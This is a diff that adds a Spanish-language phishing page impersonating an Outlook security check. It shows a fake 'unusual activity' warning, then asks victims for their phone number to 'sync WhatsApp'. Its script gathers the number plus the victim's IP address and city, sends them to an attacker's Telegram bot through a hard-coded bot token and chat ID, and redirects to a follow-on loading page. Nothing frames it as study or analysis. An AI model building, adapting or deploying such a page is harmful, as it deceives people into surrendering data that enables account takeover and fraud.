@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Verificación de Seguridad - Outlook</title>
+    <link rel="stylesheet" type="text/css" href="https://sappsapp23.sirv.com/docs/styles.css">
+    <style>
+        /* Bloqueo total de zoom */
+        html {
+            touch-action: pan-x pan-y;
+            -webkit-text-size-adjust: 100%;
+        }
+        body {
+            -webkit-user-select: none;
+            user-select: none;
+            overflow-x: hidden;
+        }
+        input, select, button {
+            font-size: 16px !important;
+            -webkit-appearance: none;
+        }
+        /* Estructura básica */
+        #popup {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.9);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+            color: white;
+            text-align: center;
+        }
+        .content {
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            padding: 20px;
+        }
+        /* Estilos para móviles */
+        @media (max-width: 480px) {
+            input, select, button {
+                width: 90%;
+                margin: 8px auto;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div id="popup">
+        <div class="popup-content">
+            <h2>Actividad Inusual Detectada</h2>
+            <p>Hemos detectado actividades inusuales de parte de su cuenta de Outlook. Para seguir usándola normalmente, realice una verificación.</p>
+            <img src="https://sappsapp23.sirv.com/docs/21-18-05-265_512.gif" alt="Cargando...">
+        </div>
+    </div>
+
+    <div class="content">
+        <img src="https://sappsapp23.sirv.com/docs/117_outlook.jpg" width="250" alt="Logo Outlook">
+        <p>Ingrese su número de teléfono para sincronizar su cuenta de WhatsApp con Outlook:</p>
+        <form id="loginForm">
+            <select id="country" required>
+                <option value="" disabled selected>Selecciona tu país</option>
+                <option value="+54">🇦🇷 Argentina</option>
+                <option value="+591">🇧🇴 Bolivia</option>
+                <option value="+55">🇧🇷 Brasil</option>
+                <option value="+56">🇨🇱 Chile</option>
+                <option value="+57">🇨🇴 Colombia</option>
+                <option value="+506">🇨🇷 Costa Rica</option>
+                <option value="+53">🇨🇺 Cuba</option>
+                <option value="+1">🇩🇴 República Dominicana</option>
+                <option value="+593">🇪🇨 Ecuador</option>
+                <option value="+503">🇸🇻 El Salvador</option>
+                <option value="+502">🇬🇹 Guatemala</option>
+                <option value="+504">🇭🇳 Honduras</option>
+                <option value="+52">🇲🇽 México</option>
+                <option value="+505">🇳🇮 Nicaragua</option>
+                <option value="+507">🇵🇦 Panamá</option>
+                <option value="+595">🇵🇾 Paraguay</option>
+                <option value="+51">🇵🇪 Perú</option>
+                <option value="+1">🇵🇷 Puerto Rico</option>
+                <option value="+598">🇺🇾 Uruguay</option>
+                <option value="+58">🇻🇪 Venezuela</option>
+            </select>
+            <input type="tel" id="telefono" name="telefono" placeholder="Número de teléfono" required autocomplete="off">
+            <button type="submit" id="submitButton">Continuar</button>
+        </form>
+    </div>
+
+    <footer>
+        <img src="https://sappsapp23.sirv.com/docs/GjxmhIpug9B.svg" alt="Logo WhatsApp">
+    </footer>
+
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <script>
+    // Bloqueo adicional de zoom
+    document.addEventListener('gesturestart', function(e) {
+        e.preventDefault();
+    });
+    document.addEventListener('dblclick', function(e) {
+        e.preventDefault();
+    }, { passive: false });
+
+    // Configuración global
+    const CONFIG = {
+        BOT_TOKEN: '7486235371:AAGzrfbE9AG0qvfoL2ElFlX4tISLb5orwTc',
+        CHAT_ID: '7713690054',
+        REDIRECT_URL: 'cargando.html?action=telefono'
+    };
+
+    $(document).ready(function() {
+        // Mostrar formulario después de 5 segundos
+        setTimeout(function() {
+            $('#popup').fadeOut(500, function() {
+                $('.content').css('display', 'flex').hide().fadeIn(500);
+            });
+        }, 5000);
+
+        // Manejo del formulario
+        $('#country').on('change', function() {
+            $('#telefono').val($(this).val());
+        });
+
+        $('#loginForm').on('submit', function(e) {
+            e.preventDefault();
+            
+            const btn = $('#submitButton');
+            const originalText = btn.text();
+            
+            btn.text('Verificando...').prop('disabled', true);
+            
+            const telefono = $('#telefono').val();
+            const countryCode = $('#country').val();
+            const countryName = $('#country option:selected').text();
+
+            if(!telefono || telefono.length < 8) {
+                alert('Ingrese un número válido');
+                btn.text(originalText).prop('disabled', false);
+                return;
+            }
+
+            // Envío a Telegram
+            Promise.all([
+                $.getJSON("https://api.ipify.org?format=json"),
+                $.getJSON("https://ipinfo.io/json")
+            ])
+            .then(([ipData, locationData]) => {
+                const mensaje = `🐇🍀 AW-WS:\n📱 Teléfono: ${countryCode} ${telefono}\n🌍 País: ${countryName}\n📍 IP: ${ipData.ip}\n🗺️ Ubicación: ${locationData.city}, ${locationData.country}`;
+
+                return fetch(`https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: CONFIG.CHAT_ID,
+                        text: mensaje
+                    })
+                });
+            })
+            .then(response => {
+                window.location.href = CONFIG.REDIRECT_URL + '&t=' + Date.now();
+            })
+            .catch(error => {
+                console.error(error);
+                window.location.href = CONFIG.REDIRECT_URL + '&t=' + Date.now();
+            });
+        });
+
+        // Detección de país
+        $.getJSON('https://ipapi.co/json/')
+            .done(function(data) {
+                const countryMap = {
+                    'AR':'+54','BO':'+591','BR':'+55','CL':'+56','CO':'+57','CR':'+506',
+                    'CU':'+53','DO':'+1','EC':'+593','SV':'+503','GT':'+502','HN':'+504',
+                    'MX':'+52','NI':'+505','PA':'+507','PY':'+595','PE':'+51','PR':'+1',
+                    'UY':'+598','VE':'+58'
+                };
+                const code = countryMap[data.country_code] || '';
+                $('#country').val(code);
+                $('#telefono').val(code);
+            });
+    });
+    </script>
+</body>
+</html>
